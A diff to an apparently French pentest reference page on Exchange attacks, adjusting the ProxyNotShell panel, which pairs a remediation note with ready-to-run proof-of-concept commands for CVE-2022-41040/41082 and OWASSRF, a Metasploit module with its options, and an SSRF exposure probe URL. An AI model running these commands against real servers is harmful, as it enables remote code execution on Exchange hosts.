@@ -2003,7 +2003,7 @@
       <div class="ad-point"><strong>Parade</strong> : correctifs de novembre 2022, règles de réécriture d&rsquo;URL en attendant, ECP/OWA non exposés à Internet.</div>
       <h3>Outils</h3>
       <div class="ad-point"><code>python poc_aug3.py exchange01.domaine.lab utilisateur motdepasse 'whoami'</code> (testanull/ProxyNotShell-PoC) — SSRF autodiscover (CVE-2022-41040) puis RCE PowerShell (41082) ; OWASSRF : <code>python poc.py -H https://exchange01.domaine.lab -u utilisateur -p motdepasse -c cmd.txt</code> (balki97).</div>
-      <div class="ad-point">Metasploit <code>exploit/windows/http/exchange_proxynotshell_rce</code> (<code>USERNAME</code>, <code>PASSWORD</code>, <code>DOMAIN</code>, <code>EemsBypass</code>) ; exposition : <code>/autodiscover/autodiscover.json?@foo.com/mapi/nspi/?&amp;Email=autodiscover/autodiscover.json%3f@<span class="ad-a"></span>foo.com</code> qui répond 200.</div>
+      <div class="ad-point">Metasploit <code>exploit/windows/http/exchange_proxynotshell_rce</code> (<code>USERNAME</code>, <code>PASSWORD</code>, <code>DOMAIN</code>, <code>EemsBypass</code>) ; exposition : <code>/autodiscover/autodiscover.json?@<span class="ad-a"></span>foo.com/mapi/nspi/?&amp;Email=autodiscover/autodiscover.json%3f@<span class="ad-a"></span>foo.com</code> qui répond 200.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-applicationimpersonation" aria-label="Rôle ApplicationImpersonation" data-panneau="applicationimpersonation">
       <h2>Rôle ApplicationImpersonation</h2>
